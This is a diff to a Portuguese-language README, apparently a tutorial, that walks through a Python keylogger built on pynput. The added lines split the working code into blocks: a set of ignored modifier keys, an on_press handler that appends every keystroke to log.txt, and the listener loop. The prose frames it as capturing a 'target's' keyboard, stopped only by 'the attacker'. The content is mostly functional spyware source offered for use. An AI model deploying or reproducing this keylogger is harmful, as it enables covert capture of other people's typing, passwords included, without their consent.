@@ -48,10 +48,66 @@ with keyboard.Listener(on_press=on_press) as listener:
     listener.join()
 ```
 
-Sobre o código começa utilizando a biblioteca pynput pegando as teclas do teclado, seguinte vêm a criação de uma variável, das seguintes teclas para ignorar.
+
+Sobre o código começa utilizando a biblioteca pynput pegando as teclas do teclado.
+
+
+``` from pynput import keyboard ```
+seguinte vêm a criação de uma variável, das seguintes teclas para ignorar
+
+
+```
+IGNORAR = {
+    
+    keyboard.Key.shift_r,
+    keyboard.Key.ctrl_l,
+    keyboard.Key.ctrl_r,
+    keyboard.Key.alt_l,
+    keyboard.Key.alt_r,
+    
+}
+```
 
 Definindo a função on_press para a seguinte tecla pressionada, em que será chamada cada vez que uma tecla for pressionada. Nessa função, se tais teclas foram digitadas serão gravadas no arquivo log.txt, com exceção  daquelas atribuidas ao AttributeError.
 
+```
+def on_press(key):
+    try: 
+        # se for uma tecla "normal" (letra, número, símboolo)
+        with open("log.txt", "a", encoding="utf-8") as f:
+            f.write(key.char)
+
+    except AttributeError:
+        with open("log.txt", "a", encoding="utf-8") as f:
+            if key == keyboard.Key.space:
+                f.write(" ")
+            elif key == keyboard.Key.enter:
+                f.write("\n")
+            elif key == keyboard.Key.tab:
+                f.write("\t")
+            elif key == keyboard.Key.backspace:
+                f.write(" ")
+            elif key == keyboard.Key.esc:
+                f.write(" [ESC] ")
+            elif key in IGNORAR:
+                pass 
+            else:
+                f.write(f"[{key}] ")
+
+```
+
 e por último temos a definido a função que vai caracterizar o programa como keylogger que vai possibilitar escutarmos do teclado do alvo.
 
+
+```
+with keyboard.Listener(on_press=on_press) as listener:
+```
+
+
 já a listener. join() define a execução do programa manualmente, para parar deve ser feito pelo atacante.
+
+
+```
+listener.join()
+```
+
